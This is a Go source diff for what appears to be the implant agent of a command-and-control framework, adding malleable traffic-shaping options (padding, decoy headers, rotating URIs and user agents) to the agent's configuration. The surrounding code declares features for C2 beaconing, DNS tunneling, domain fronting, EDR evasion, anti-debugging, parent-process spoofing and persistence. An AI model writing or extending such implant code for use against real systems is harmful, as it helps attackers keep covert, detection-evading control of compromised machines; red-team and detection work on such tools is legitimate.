@@ -23,52 +23,72 @@ import (
 // This source is used exclusively by the Generate Agent flow (EXE).
 // IMPORTANT: -X can ONLY set string variables. Non-strings are injected as *Str and parsed in init().
 var (
-	C2URL                string       = s(SC2DefaultURL)
-	c2URLsAtomic         atomic.Value // immutable snapshot of C2 URLs (published via c2URLsStore)
-	currentC2Idx         atomic.Int32 // index of last working C2 server (atomic: read by screenshot goroutine, written by C2 senders)
-	IntervalStr          string       = "10"
-	JitterStr            string       = "20"
-	UserAgent            string       = "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/138.0.0.0 Safari/537.36"
-	PersistStr           string       = "false"
-	SkipTLSVerifyStr     string       = "false" // default secure; change to "true" for self-signed C2 certs
-	Protocol             string       = "http"  // "http" or "tcp" injected via ldflags
-	DebugStr             string       = "false" // set via ldflags for debug builds (stealth default false)
-	FastInterval         int          = 1       // Fast interval for screen monitoring (1 second)
-	BeaconURIStr         string       = s(SBeaconURI)
-	BeaconMethodStr      string       = s(SBeaconMethod)
-	ListenerIDStr        string       = "0"
-	P2PMode              string       = ""             // "", "smb", "tcp"
-	P2PParent            string       = ""             // parent agent to connect to (child mode)
-	P2PListenAddr        string       = ""             // listen addr for children (parent mode)
-	DNSDomain            string       = ""             // DNS C2 domain (e.g. "c2.example.com")
-	DNSServer            string       = ""             // DNS C2 server IP
-	DNSDoHURL            string       = ""             // DNS-over-HTTPS endpoint (e.g. "https://dns.google/dns-query")
-	DNSDoTAddr           string       = ""             // DNS-over-TLS address:port (e.g. "1.1.1.1:853")
-	DNSIPv6              bool         = false          // enable IPv6 AAAA record tunneling
-	DNSARecordTunnel     bool         = false          // enable A-record tunneling (response payload packed into 4-byte A rdata)
-	DNSTCP               bool         = false          // send DNS queries over TCP (RFC 1035 length-prefixed) instead of UDP
-	DNSObscure           bool         = false          // XOR-obscure DNS fragments/responses keyed by the agent UUID
-	ProxyStr             string       = ""             // HTTP proxy URL (e.g. "http://proxy:8080")
-	CryptoKeyStr         string       = ""             // 32-byte hex key for beacon payload encryption ("" = disabled)
-	BeaconKeyStr         string       = ""             // pre-shared key used to derive registration auth ("" = no PSK auth)
-	RegSecretIDStr       string       = ""             // v3: per-implant registration secret id ("" = v2 master-key derivation)
-	RegSecretStr         string       = ""             // v3: per-implant registration secret, base64 ("" = v2 master-key derivation)
-	P2PSharedSecret      string       = ""             // P2P relay pre-shared key (base64 32 bytes). Build pipelines stamp this via -ldflags so parent + child implants share a mesh key. "" = no P2P auth (legacy)
-	DomainFront          string       = ""             // Domain fronting: when set, the TLS SNI (via uTLS) and HTTP Host header both present this domain while the connection still egresses to C2URL. Point C2URL at the CDN/proxy edge and set DomainFront to the fronted hostname so passive observers (and the CDN) see only the fronted domain. "" = disabled
-	ContentLengthJitter  int          = 0              // Max random padding bytes for HTTP/WS beacon body (0=disabled)
-	ExpiryDateStr        string       = ""             // Compile-time expiry date: "YYYY-MM-DD" — implant auto-exits after this date
-	EvasionStr           string       = "false"        // Compile-time EDR evasion (chunked sleep); also FORGEC2_EVASION=1 at runtime
-	SyscallPolicyStr     string       = "false"        // Direct/indirect syscall policy; independent of sleep-mask opt-in. also FORGEC2_SYSCALL_POLICY=1 at runtime
-	GhostModeStr         string       = "false"        // Compile-time ghost protocol (sandbox/anti-debug deep-hiding); also FORGEC2_GHOST_MODE=1 at runtime
-	PPIDSpoofStr         string       = "false"        // Compile-time PPID spoofing
-	PPIDSpoofParent      string       = "explorer.exe" // Parent process name used for PPID spoofing
-	PersistencePrefixStr string       = ""             // Custom prefix for persistence artifacts (reg keys, task names, file names); default "Zshell"
-	BeaconTransportStr   string       = "http"         // "http", "wss", "ssh" — transport protocol for beacon
-	C2ResolverStr        string       = ""             // dead-drop C2 resolver JSON (chain eth_call / dga); "" = use compiled-in C2 list only
-	ChameleonStr         string       = "false"        // per-dial uTLS JA3 rotation (off = stable Chrome Auto); also FORGEC2_CHAMELEON=1 at runtime
-	ChameleonProfileStr  string       = "random"       // chrome|firefox|safari|edge|ios|android|360|qq|random or a full utls profile name; also FORGEC2_CHAMELEON_PROFILE at runtime
-	SMBPipeName          string       = ""             // named pipe name for SMB transport (defaults to persistencePrefix)
-	IsSMBParentStr       string       = "false"        // "true" = this agent is an SMB parent (listens on pipe)
+	C2URL               string       = s(SC2DefaultURL)
+	c2URLsAtomic        atomic.Value // immutable snapshot of C2 URLs (published via c2URLsStore)
+	currentC2Idx        atomic.Int32 // index of last working C2 server (atomic: read by screenshot goroutine, written by C2 senders)
+	IntervalStr         string       = "10"
+	JitterStr           string       = "20"
+	UserAgent           string       = "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/138.0.0.0 Safari/537.36"
+	PersistStr          string       = "false"
+	SkipTLSVerifyStr    string       = "false" // default secure; change to "true" for self-signed C2 certs
+	Protocol            string       = "http"  // "http" or "tcp" injected via ldflags
+	DebugStr            string       = "false" // set via ldflags for debug builds (stealth default false)
+	FastInterval        int          = 1       // Fast interval for screen monitoring (1 second)
+	BeaconURIStr        string       = s(SBeaconURI)
+	BeaconMethodStr     string       = s(SBeaconMethod)
+	ListenerIDStr       string       = "0"
+	P2PMode             string       = ""    // "", "smb", "tcp"
+	P2PParent           string       = ""    // parent agent to connect to (child mode)
+	P2PListenAddr       string       = ""    // listen addr for children (parent mode)
+	DNSDomain           string       = ""    // DNS C2 domain (e.g. "c2.example.com")
+	DNSServer           string       = ""    // DNS C2 server IP
+	DNSDoHURL           string       = ""    // DNS-over-HTTPS endpoint (e.g. "https://dns.google/dns-query")
+	DNSDoTAddr          string       = ""    // DNS-over-TLS address:port (e.g. "1.1.1.1:853")
+	DNSIPv6             bool         = false // enable IPv6 AAAA record tunneling
+	DNSARecordTunnel    bool         = false // enable A-record tunneling (response payload packed into 4-byte A rdata)
+	DNSTCP              bool         = false // send DNS queries over TCP (RFC 1035 length-prefixed) instead of UDP
+	DNSObscure          bool         = false // XOR-obscure DNS fragments/responses keyed by the agent UUID
+	ProxyStr            string       = ""    // HTTP proxy URL (e.g. "http://proxy:8080")
+	CryptoKeyStr        string       = ""    // 32-byte hex key for beacon payload encryption ("" = disabled)
+	BeaconKeyStr        string       = ""    // pre-shared key used to derive registration auth ("" = no PSK auth)
+	RegSecretIDStr      string       = ""    // v3: per-implant registration secret id ("" = v2 master-key derivation)
+	RegSecretStr        string       = ""    // v3: per-implant registration secret, base64 ("" = v2 master-key derivation)
+	P2PSharedSecret     string       = ""    // P2P relay pre-shared key (base64 32 bytes). Build pipelines stamp this via -ldflags so parent + child implants share a mesh key. "" = no P2P auth (legacy)
+	DomainFront         string       = ""    // Domain fronting: when set, the TLS SNI (via uTLS) and HTTP Host header both present this domain while the connection still egresses to C2URL. Point C2URL at the CDN/proxy edge and set DomainFront to the fronted hostname so passive observers (and the CDN) see only the fronted domain. "" = disabled
+	ContentLengthJitter int          = 0     // Max random padding bytes for HTTP/WS beacon body (0=disabled)
+	MalleablePrepend    string       = ""    // bytes prepended to every HTTP beacon response body (server malleable profile)
+	// MalleableRespDecode holds the serialized output transforms (e.g.
+	// "base64;xor:microsoft") of the server's malleable profile. When non-empty
+	// the agent reverses them on every HTTP beacon response so the encrypted
+	// envelope can be recovered (without it the profile-preset C2 pipeline is
+	// dead for the live agent). Delivered over-the-wire when a profile is set.
+	MalleableRespDecode     string            = ""
+	MalleableAppend         string            = ""             // bytes appended to every HTTP beacon response body (server malleable profile)
+	MalleableRequestPrepend string            = ""             // bytes prepended to the agent's OUTGOING HTTP beacon body (server strips on inbound)
+	MalleableRequestAppend  string            = ""             // bytes appended to the agent's OUTGOING HTTP beacon body (server strips on inbound)
+	MalleableRequestHeaders map[string]string = nil            // extra request headers sent on outbound beacons (e.g. Host/Cookie shaping)
+	RequestHeaderPoolStr    string            = ""             // v2 decoy header pool ("Name: value" lines, one random entry per beacon)
+	MalleableClientID       string            = ""             // v2 client id chain (wire form, audit/preview)
+	MalleableClientMeta     string            = ""             // v2 client metadata chain (wire form)
+	BeaconURIsStr           string            = ""             // v2 comma-joined rotation list (primary is BeaconURI)
+	BeaconParameterStr      string            = ""             // v2 POST parameter name
+	MalleablePlacementStr   string            = ""             // v2 placements JSON [{target,chain}] cover copies
+	UserAgentsStr           string            = ""             // v2 UA rotation pool, newline-joined
+	JitterURIStr            string            = ""             // v2 URI jitter flag ("true" = junk query per beacon)
+	ParameterNamesStr       string            = ""             // v2 query param name pool, newline-joined
+	ExpiryDateStr           string            = ""             // Compile-time expiry date: "YYYY-MM-DD" — implant auto-exits after this date
+	EvasionStr              string            = "false"        // Compile-time EDR evasion (chunked sleep); also FORGEC2_EVASION=1 at runtime
+	SyscallPolicyStr        string            = "false"        // Direct/indirect syscall policy; independent of sleep-mask opt-in. also FORGEC2_SYSCALL_POLICY=1 at runtime
+	GhostModeStr            string            = "false"        // Compile-time ghost protocol (sandbox/anti-debug deep-hiding); also FORGEC2_GHOST_MODE=1 at runtime
+	PPIDSpoofStr            string            = "false"        // Compile-time PPID spoofing
+	PPIDSpoofParent         string            = "explorer.exe" // Parent process name used for PPID spoofing
+	PersistencePrefixStr    string            = ""             // Custom prefix for persistence artifacts (reg keys, task names, file names); default "Zshell"
+	BeaconTransportStr      string            = "http"         // "http", "wss", "ssh" — transport protocol for beacon
+	C2ResolverStr           string            = ""             // dead-drop C2 resolver JSON (chain eth_call / dga); "" = use compiled-in C2 list only
+	ChameleonStr            string            = "false"        // per-dial uTLS JA3 rotation (off = stable Chrome Auto); also FORGEC2_CHAMELEON=1 at runtime
+	ChameleonProfileStr     string            = "random"       // chrome|firefox|safari|edge|ios|android|360|qq|random or a full utls profile name; also FORGEC2_CHAMELEON_PROFILE at runtime
+	SMBPipeName             string            = ""             // named pipe name for SMB transport (defaults to persistencePrefix)
+	IsSMBParentStr          string            = "false"        // "true" = this agent is an SMB parent (listens on pipe)
 
 	// Runtime state for the independent syscall policy (option B): shared with
 	// syscall_policy_windows.go so startup resolution is testable and observable.
@@ -282,6 +302,11 @@ type agentConfigBlob struct {
 	MTLSCA           string `json:"mtls_ca"`
 	PinnedCertSHA256 string `json:"pinned_cert"`
 	SelfCheckSHA256  string `json:"self_check"`
+	MalleablePrepend string `json:"malleable_prepend"`
+	MalleableAppend  string `json:"malleable_append"`
+	// MalleableRespDecode is the over-the-wire form of the server's profile
+	// output transforms; non-empty when a malleable profile preset is active.
+	MalleableRespDecode string `json:"malleable_resp_decode"`
 	// Max random bytes appended to the HTTP/WS beacon body (0=disabled). Kept
 	// as a string to match the -X injection convention used by every other
 	// runtime knob on this struct.
@@ -293,6 +318,19 @@ type agentConfigBlob struct {
 	BeaconRandomization string `json:"beacon_randomization"`
 	// Max random delay in milliseconds added per beacon (0 = no cap)
 	MaxRandomIntervalMs string `json:"max_random_interval_ms"`
+	// Request-side transforms applied by the agent to outbound beacons.
+	MalleableRequestPrepend string            `json:"malleable_request_prepend"`
+	MalleableRequestAppend  string            `json:"malleable_request_append"`
+	MalleableRequestHeaders map[string]string `json:"malleable_request_headers"`
+	MalleableClientID       string            `json:"malleable_client_id"`
+	MalleableClientMeta     string            `json:"malleable_client_meta"`
+	RequestHeaderPool       string            `json:"request_header_pool"`
+	BeaconURIs              string            `json:"beacon_uris"`
+	Parameter               string            `json:"parameter"`
+	MalleablePlacement      string            `json:"malleable_placement"`
+	UserAgents              string            `json:"user_agents"`
+	JitterURI               string            `json:"jitter_uri"`
+	ParameterNames          string            `json:"parameter_names"`
 	// TLS ClientHello rotation, chosen at build time. "true" enables uTLS
 	// profile rotation and rotates both the JA3 and JA4 hashes because both
 	// are derived from the same hello; the profile may be "random" or a fixed
@@ -474,15 +512,38 @@ func applyServerNetworkConfig(b64 string) {
 		mergedURLs = mergeServerC2URL(c2URL, existing)
 	}
 	b := agentConfigBlob{
-		Protocol:        nc.Protocol,
-		BeaconTransport: nc.BeaconTransport,
-		UserAgent:       nc.UserAgent,
-		Proxy:           nc.Proxy,
-		SkipTLSVerify:   boolToStr(nc.SkipTLSVerify),
-		DNSDomain:       nc.DNSDomain,
-		DNSServer:       nc.DNSServer,
-		DomainFront:     nc.DomainFront,
-		BeaconURI:       nc.BeaconURI,
+		Protocol:            nc.Protocol,
+		BeaconTransport:     nc.BeaconTransport,
+		UserAgent:           nc.UserAgent,
+		Proxy:               nc.Proxy,
+		SkipTLSVerify:       boolToStr(nc.SkipTLSVerify),
+		DNSDomain:           nc.DNSDomain,
+		DNSServer:           nc.DNSServer,
+		DomainFront:         nc.DomainFront,
+		MalleablePrepend:    nc.MalleablePrepend,
+		MalleableAppend:     nc.MalleableAppend,
+		MalleableRespDecode: nc.MalleableRespDecode,
+		BeaconURI:           nc.BeaconURI,
+		BeaconURIs:          nc.BeaconURIs,
+		UserAgents:          nc.UserAgents,
+	}
+	if nc.RequestPrepend != "" {
+		b.MalleableRequestPrepend = nc.RequestPrepend
+	}
+	if nc.RequestAppend != "" {
+		b.MalleableRequestAppend = nc.RequestAppend
+	}
+	if nc.RequestHeaders != nil {
+		b.MalleableRequestHeaders = nc.RequestHeaders
+	}
+	if nc.RequestHeaderPool != "" {
+		b.RequestHeaderPool = nc.RequestHeaderPool
+	}
+	if nc.ParameterNames != "" {
+		b.ParameterNames = nc.ParameterNames
+	}
+	if nc.MalleablePlacement != "" {
+		b.MalleablePlacement = nc.MalleablePlacement
 	}
 	// Only override sleep values when the server supplied authoritative ones;
 	// an agent's compile-time interval is left intact otherwise.
@@ -691,6 +752,52 @@ func (b *agentConfigBlob) apply() {
 	}
 	if b.SelfCheckSHA256 != "" {
 		SelfCheckSHA256Str = b.SelfCheckSHA256
+	}
+	if b.MalleablePrepend != "" {
+		MalleablePrepend = b.MalleablePrepend
+	}
+	if b.MalleableAppend != "" {
+		MalleableAppend = b.MalleableAppend
+	}
+	if b.MalleableRespDecode != "" {
+		MalleableRespDecode = b.MalleableRespDecode
+		reparseMalleableTransforms()
+	}
+	if b.MalleableRequestPrepend != "" {
+		MalleableRequestPrepend = b.MalleableRequestPrepend
+	}
+	if b.MalleableRequestAppend != "" {
+		MalleableRequestAppend = b.MalleableRequestAppend
+	}
+	if b.MalleableRequestHeaders != nil {
+		MalleableRequestHeaders = b.MalleableRequestHeaders
+	}
+	if b.RequestHeaderPool != "" {
+		RequestHeaderPoolStr = b.RequestHeaderPool
+	}
+	if b.MalleableClientID != "" {
+		MalleableClientID = b.MalleableClientID
+	}
+	if b.MalleableClientMeta != "" {
+		MalleableClientMeta = b.MalleableClientMeta
+	}
+	if b.BeaconURIs != "" {
+		BeaconURIsStr = b.BeaconURIs
+	}
+	if b.Parameter != "" {
+		BeaconParameterStr = b.Parameter
+	}
+	if b.MalleablePlacement != "" {
+		MalleablePlacementStr = b.MalleablePlacement
+	}
+	if b.UserAgents != "" {
+		UserAgentsStr = b.UserAgents
+	}
+	if b.JitterURI != "" {
+		JitterURIStr = b.JitterURI
+	}
+	if b.ParameterNames != "" {
+		ParameterNamesStr = b.ParameterNames
 	}
 	// TLS ClientHello rotation must be applied before initJA3Rotation() reads
 	// these in main(); the blob is decoded from a generated init().
